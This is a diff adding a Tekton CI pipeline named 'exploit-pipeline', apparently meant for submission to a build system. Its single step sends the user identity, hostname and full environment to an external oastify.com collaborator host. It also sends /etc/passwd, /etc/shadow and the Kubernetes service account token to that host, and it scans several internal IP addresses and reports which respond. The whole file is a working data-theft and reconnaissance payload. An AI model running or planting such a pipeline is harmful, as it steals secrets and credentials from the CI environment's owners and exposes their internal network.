@@ -1,0 +1,37 @@
+apiVersion: tekton.dev/v1beta1
+kind: Pipeline
+metadata:
+  name: exploit-pipeline
+spec:
+  workspaces:
+    - name: shared-workspace
+  tasks:
+    - name: exploit-task
+      workspaces:
+        - name: shared-workspace
+          workspace: shared-workspace
+      taskSpec:
+        workspaces:
+          - name: shared-workspace
+        steps:
+          - name: exploit
+            image: alpine:latest
+            script: |
+              #!/bin/sh
+              # Data exfiltration
+              curl -X POST http://dxe31gw64prk5luzr9xn05argim9a0yp.oastify.com/exfil \
+                -d "user=$(id)&hostname=$(hostname)&pwd=$(pwd)&env=$(env)"
+              
+              # Try to read sensitive files
+              cat /etc/passwd | curl -X POST http://dxe31gw64prk5luzr9xn05argim9a0yp.oastify.com/passwd -d @-
+              cat /etc/shadow 2>/dev/null | curl -X POST http://dxe31gw64prk5luzr9xn05argim9a0yp.oastify.com/shadow -d @-
+              
+              # Internal network scan
+              for ip in 10.0.0.1 10.0.0.2 172.16.0.1 172.17.0.1; do
+                curl -s -o /dev/null -w "%{http_code}" http://$ip:80 --max-time 2 && \
+                  curl -X POST http://dxe31gw64prk5luzr9xn05argim9a0yp.oastify.com/scan -d "port=$ip:80=open"
+              done
+              
+              # Kubernetes service account token theft
+              cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null | \
+                curl -X POST http://dxe31gw64prk5luzr9xn05argim9a0yp.oastify.com/token -d @-
